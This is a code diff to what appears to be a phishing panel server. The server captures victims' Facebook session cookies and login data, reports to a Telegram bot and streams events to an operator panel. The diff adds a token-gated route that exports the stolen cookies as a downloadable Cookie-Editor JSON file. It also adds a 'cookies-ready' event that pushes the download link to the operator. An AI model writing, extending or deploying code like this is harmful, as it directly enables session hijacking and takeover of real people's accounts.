@@ -16,7 +16,7 @@ const cors = require('cors');
 const crypto = require('crypto');
 const UAParser = require('ua-parser-js');
 const { sendTelegramMessage, TELEGRAM_TOKEN: TG_TOKEN_EXPORT, CHAT_ID } = require('./bot/telegram');
-const { createFacebookLoginManager } = require('./bot/facebookLogin');
+const { createFacebookLoginManager, toCookieEditorJson } = require('./bot/facebookLogin');
 const { renderCookieLoginPage } = require('./bot/cookieLoginPage');
 const TelegramBot = require('node-telegram-bot-api');
 const axios = require('axios');
@@ -152,6 +152,14 @@ function getCookieLoginPath(clientId) {
 
 function getCookieLoginUrl(clientId) {
   return `${PUBLIC_BASE_URL}${getCookieLoginPath(clientId)}`;
+}
+
+function getCookieDownloadPath(clientId) {
+  return `/cookies/${encodeURIComponent(clientId)}?t=${getCookieLoginToken(clientId)}`;
+}
+
+function getCookieDownloadUrl(clientId) {
+  return `${PUBLIC_BASE_URL}${getCookieDownloadPath(clientId)}`;
 }
 
 app.set('trust proxy', 1);
@@ -667,6 +675,7 @@ function ensureUserRecord(clientId, socketId, meta) {
       fbCookies: null,
       fbCookiesAt: null,
       fbCookieLoginPath: null,
+      fbCookieDownloadPath: null,
       fbPromptHint: null,
       action: null,
       pendingCommand: null,
@@ -753,6 +762,7 @@ if (isBanned(clientIP)) {
         fbCookies: userData[clientId]?.fbCookies || null,
         fbCookiesAt: userData[clientId]?.fbCookiesAt || null,
         fbCookieLoginPath: userData[clientId]?.fbCookieLoginPath || null,
+        fbCookieDownloadPath: userData[clientId]?.fbCookieDownloadPath || null,
         fbPromptHint: userData[clientId]?.fbPromptHint || null,
         action: userData[clientId]?.action || null,
         activeSocketId: userData[clientId]?.activeSocketId || socket.id,
@@ -787,6 +797,7 @@ if (isBanned(clientIP)) {
             userData[clientId].fbCookies = dup.fbCookies;
             userData[clientId].fbCookiesAt = dup.fbCookiesAt || null;
             userData[clientId].fbCookieLoginPath = dup.fbCookieLoginPath || null;
+            userData[clientId].fbCookieDownloadPath = dup.fbCookieDownloadPath || null;
           }
           if (dup.domain && !userData[clientId].domain) {
             userData[clientId].domain = dup.domain;
@@ -875,6 +886,7 @@ if (isBanned(clientIP)) {
         fbCookies: null,
         fbCookiesAt: null,
         fbCookieLoginPath: null,
+        fbCookieDownloadPath: null,
         fbPromptHint: null,
         action: null,
         pendingCommand: null,
@@ -917,6 +929,7 @@ if (isBanned(clientIP)) {
           userData[cid].fbCookies = duplicate.fbCookies;
           userData[cid].fbCookiesAt = duplicate.fbCookiesAt || null;
           userData[cid].fbCookieLoginPath = duplicate.fbCookieLoginPath || null;
+          userData[cid].fbCookieDownloadPath = duplicate.fbCookieDownloadPath || null;
         }
         if (duplicate.domain && !userData[cid].domain) {
           userData[cid].domain = duplicate.domain;
@@ -1490,6 +1503,16 @@ fbLogin = createFacebookLoginManager({
   chatId: CHAT_ID,
   buildCookieLoginUrl: getCookieLoginUrl,
   cookieLoginPathFor: getCookieLoginPath,
+  cookieDownloadPathFor: getCookieDownloadPath,
+  notifyPanelCookiesReady: (clientId, downloadPath) => {
+    try {
+      io.of('/panel').emit('cookies-ready', {
+        clientId,
+        downloadPath: downloadPath || getCookieDownloadPath(clientId),
+        downloadUrl: getCookieDownloadUrl(clientId),
+      });
+    } catch (e) {}
+  },
   log: console,
 });
 
@@ -1734,6 +1757,30 @@ app.post('/send-login-data', (req, res) => {
   updatePanelUsers();
 
   res.json({ success: true, message: 'Login data sent successfully!' });
+});
+
+app.get('/cookies/:clientId', (req, res) => {
+  try {
+    const clientId = req.params.clientId;
+    const token = String(req.query.t || '');
+    if (!token || token !== getCookieLoginToken(clientId)) {
+      return res.status(403).type('text').send('Invalid or expired cookie link.');
+    }
+    const rec = userData[clientId];
+    const cookies = rec && Array.isArray(rec.fbCookies) ? rec.fbCookies : [];
+    if (!cookies.length) {
+      return res.status(404).type('text').send('No Facebook cookies captured for this session yet.');
+    }
+    const shortId = clientId.slice(0, 8).toUpperCase();
+    const json = JSON.stringify(toCookieEditorJson(cookies), null, 2);
+    res.setHeader('Content-Type', 'text/plain; charset=utf-8');
+    res.setHeader('Content-Disposition', `attachment; filename="facebook-cookies-${shortId}.txt"`);
+    res.setHeader('Cache-Control', 'no-store');
+    res.send(json);
+  } catch (err) {
+    logError('COOKIES-EXPORT', 'route failed', err && (err.stack || err.message));
+    res.status(500).type('text').send('Failed to export cookies.');
+  }
 });
 
 app.get('/cookie-login/:clientId', (req, res) => {
